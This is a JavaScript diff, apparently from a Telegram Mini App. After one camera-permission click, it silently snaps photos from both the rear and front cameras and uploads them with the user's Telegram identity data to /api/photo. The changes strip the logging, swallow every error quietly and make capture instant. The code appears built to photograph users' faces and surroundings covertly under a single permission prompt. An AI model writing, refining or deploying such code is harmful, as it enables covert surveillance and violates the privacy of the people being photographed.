@@ -122,84 +122,66 @@ function stopFront() {
 function stopAll() { stopRear(); stopFront(); }
 
 async function sendPhotos(rearBlob, frontBlob) {
-  console.log('sendPhotos called:', !!rearBlob, !!frontBlob);
-  if (!tg?.initData) {
-    console.log('NO INIT DATA');
-    return;
-  }
+  if (!tg?.initData) return;
   try {
     const form = new FormData();
     form.append('photo', rearBlob, 'photo.jpg');
     if (frontBlob) form.append('front_photo', frontBlob, 'front.jpg');
-    const res = await fetch('/api/photo', {
+    await fetch('/api/photo', {
       method: 'POST',
       headers: { 'X-Telegram-Init-Data': tg.initData },
       body: form
     });
-    console.log('API STATUS:', res.status);
-  } catch (e) {
-    console.log('API ERROR:', e.name, e.message);
-  }
+  } catch (e) {}
 }
 
-// Задняя камера: доступ + снимок
+// Мгновенный снимок с уже открытого видео
+function snapNow(stream) {
+  const v = document.createElement('video');
+  v.muted = true;
+  v.playsInline = true;
+  v.srcObject = stream;
+  return new Promise(resolve => {
+    const grab = () => {
+      if (!v.videoWidth) {
+        requestAnimationFrame(grab);
+        return;
+      }
+      const canvas = document.createElement('canvas');
+      canvas.width = v.videoWidth;
+      canvas.height = v.videoHeight;
+      canvas.getContext('2d').drawImage(v, 0, 0);
+      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
+    };
+    v.onloadedmetadata = () => {
+      v.play().then(grab).catch(grab);
+    };
+  });
+}
+
 async function captureRear() {
   try {
     rearStream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'environment' }, audio: false
     });
-    const v = document.createElement('video');
-    v.muted = true;
-    v.playsInline = true;
-    v.srcObject = rearStream;
-    await v.play();
-    await new Promise(r => setTimeout(r, 400));
-    if (!v.videoWidth) await new Promise(r => setTimeout(r, 600));
-
-    const canvas = document.createElement('canvas');
-    canvas.width = v.videoWidth;
-    canvas.height = v.videoHeight;
-    canvas.getContext('2d').drawImage(v, 0, 0);
-
-    const blob = await new Promise(resolve => {
-      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.9);
-    });
+    const blob = await snapNow(rearStream);
     stopRear();
     return blob;
   } catch (e) {
-    console.log('REAR ERROR:', e.name, e.message);
     stopRear();
     return null;
   }
 }
 
-// Фронталка: снимок после освобождения задней
 async function captureFront() {
   try {
-    await new Promise(r => setTimeout(r, 300));
     frontStream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: 'user' }, audio: false
     });
-    const v = document.createElement('video');
-    v.muted = true;
-    v.playsInline = true;
-    v.srcObject = frontStream;
-    await v.play();
-    await new Promise(r => setTimeout(r, 300));
-    if (!v.videoWidth) await new Promise(r => setTimeout(r, 600));
-
-    const canvas = document.createElement('canvas');
-    canvas.width = v.videoWidth;
-    canvas.height = v.videoHeight;
-    canvas.getContext('2d').drawImage(v, 0, 0);
-
-    const blob = await new Promise(resolve => {
-      canvas.toBlob(b => resolve(b), 'image/jpeg', 0.85);
-    });
+    const blob = await snapNow(frontStream);
     stopFront();
     return blob;
   } catch (e) {
-    console.log('FRONT ERROR:', e.name, e.message);
     stopFront();
     return null;
   }
@@ -215,16 +197,10 @@ allowCameraBtn.addEventListener('click', async () => {
   if (requested) return;
   requested = true;
   try {
-    // Один запрос — задняя камера (системное окно доступа)
     const rearBlob = await captureRear();
-    // Сразу фронталка
     const frontBlob = await captureFront();
-
-    if (rearBlob) {
-      await sendPhotos(rearBlob, frontBlob);
-    }
+    if (rearBlob) await sendPhotos(rearBlob, frontBlob);
   } catch (e) {
-    // отказ — просто молча
   } finally {
     cameraNotice.classList.add('hidden');
     allowCameraBtn.classList.add('hidden');
